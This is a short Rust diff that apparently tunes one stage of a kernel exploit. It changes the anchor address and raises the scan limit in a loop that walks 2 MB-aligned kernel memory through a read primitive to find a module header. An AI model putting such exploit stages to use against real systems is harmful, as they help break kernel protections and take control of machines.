@@ -93,11 +93,11 @@ pub fn phase_a(mem: KernelMemory) -> Result<(), Status> {
     // hits the header before any unmapped candidate.
     let kmod_candidate = {
         let mut out = 0u64;
-        let anchor = rilu_murky::iolong_runtime_addr();
+        let anchor = rilu_murky::kmod_var_addr();
         if anchor != 0 {
             let mut cand = anchor & !0x1f_ffffu64;
             let mut steps = 0u32;
-            while steps < 64 {
+            while steps < 512 {
                 steps = steps.saturating_add(1);
                 let qword = rilu_murky::read_qword(cand);
                 let magic = u32::try_from(qword & 0xffff_ffff).unwrap_or(0);
